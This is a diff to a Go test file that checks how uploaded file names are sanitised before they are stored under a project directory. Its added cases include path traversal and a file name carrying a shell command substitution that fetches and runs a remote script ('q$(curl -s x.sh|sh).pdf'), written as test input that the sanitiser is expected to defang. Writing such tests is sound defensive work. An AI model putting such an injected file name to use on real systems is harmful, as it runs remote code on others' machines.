@@ -27,14 +27,23 @@ func TestSaveInput_KeepsTheNameBeneathTheProjectDirectory(t *testing.T) {
 		want string
 	}{
 		{name: "../../evil.sh", want: "evil.sh"},
-		{name: "a\nb.pdf", want: "ab.pdf"},
+		{name: "a\nb.pdf", want: "a_b.pdf"},
 		{name: "", want: "file"},
 		{name: "..", want: "file"},
 		{name: "/", want: "file"},
 		{name: ".", want: "file"},
 		{name: strings.Repeat("я", 150) + ".pdf", want: strings.Repeat("я", 98) + ".pdf"},
 		{name: "отчёт за май.pdf", want: "отчёт за май.pdf"},
-		{name: "  a\x00\xff.pdf  ", want: "a.pdf"},
+		{name: "отче\u0308т за маи\u0306.pdf", want: "отче\u0308т за маи\u0306.pdf"},
+		{name: "  quarterly numbers.pdf  ", want: "quarterly numbers.pdf"},
+		{name: "q$(curl -s x.sh|sh).pdf", want: "q__curl -s x.sh_sh_.pdf"},
+		{name: "q$().pdf", want: "q___.pdf"},
+		{name: "`report`.pdf", want: "_report_.pdf"},
+		{name: "'report'.pdf", want: "_report_.pdf"},
+		{name: "\"report\".pdf", want: "_report_.pdf"},
+		{name: "a;|&<>.pdf", want: "a_____.pdf"},
+		{name: "a\\b.pdf", want: "a_b.pdf"},
+		{name: "  a\x00\xff.pdf  ", want: "a__.pdf"},
 	} {
 		t.Run(tc.name, func(t *testing.T) {
 			first, err := SaveInput(7, 42, tc.name, []byte("bytes"))
@@ -98,7 +107,7 @@ func TestInspect_RefusesWhatIsNotARegularFile(t *testing.T) {
 	assert.Equal(t, []File{{Path: path, Size: 3}}, files)
 }
 
-func TestUploaded_IsLexical(t *testing.T) {
+func TestUploaded_AcceptsOnlyFilesKeptForTheProject(t *testing.T) {
 	t.Setenv("HOME", t.TempDir())
 
 	project, err := coagenthome.ProcessProjectDir(7)
